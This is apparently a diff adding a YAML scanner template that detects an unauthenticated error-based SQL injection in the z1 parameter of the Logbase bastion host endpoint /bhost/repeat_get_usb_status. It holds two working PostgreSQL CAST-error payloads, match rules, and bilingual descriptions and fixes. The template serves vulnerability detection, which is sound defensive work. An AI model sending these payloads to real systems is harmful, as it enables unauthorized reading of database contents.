@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-logbase-usbstatus-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/bhost/repeat_get_usb_status"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "z1=1' or 7778=CAST((SELECT version())::text AS NUMERIC) --"
+    AdditionalParams: ''
+    Remark: "CAST 报错注入使 PostgreSQL 版本号回显"
+    ExecuteCondition: ''
+  - Method: POST
+    Url: "/bhost/repeat_get_usb_status"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "z1=1' AND 5564=CAST((CHR(113)||CHR(113)||CHR(106)||CHR(107)||CHR(113))||(SELECT (CASE WHEN (5564=5564) THEN 1 ELSE 0 END))::text||(CHR(113)||CHR(107)||CHR(120)||CHR(107)||CHR(113)) AS NUMERIC) AND 'nhda'='nhda"
+    AdditionalParams: ''
+    Remark: "CAST 报错注入回显固定标记 qqjkq1qkxkq"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: regex
+    Content: "PostgreSQL +[0-9]+(\\.[0-9]+)+"
+    Logic: "and"
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "qqjkq1qkxkq"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 86
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: ''
+Lang: []
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "思福迪 Logbase 堡垒机 repeat_get_usb_status SQL注入"
+    Description: |
+      思福迪 Logbase 运维安全网关 /bhost/repeat_get_usb_status 接口的 z1 参数未过滤即拼入 PostgreSQL 查询，未授权即可报错注入读取数据。
+      判定依据（双重确认）：第 1 步 CAST 报错使响应回显 PostgreSQL 版本号（正则匹配），第 2 步回显固定标记 qqjkq1qkxkq；两条规则同时命中才判定，正常响应不会包含数据库错误页特征。
+    Solution: |
+      升级产品版本；对 z1 参数做类型校验与参数化查询；限制接口访问来源。
+  en:
+    Name: "Logbase Bastion Host repeat_get_usb_status SQL Injection"
+    Description: |
+      The z1 parameter of /bhost/repeat_get_usb_status in Logbase bastion hosts is concatenated into PostgreSQL queries unsanitized; unauthenticated error-based injection is possible.
+      Detection (double confirmation): step 1 triggers a CAST error echoing the PostgreSQL version (regex), step 2 echoes the fixed marker qqjkq1qkxkq; both rules must hit, and normal responses never contain database error output.
+    Solution: |
+      Upgrade the product; validate z1 and use parameterized queries; restrict access to the endpoint.
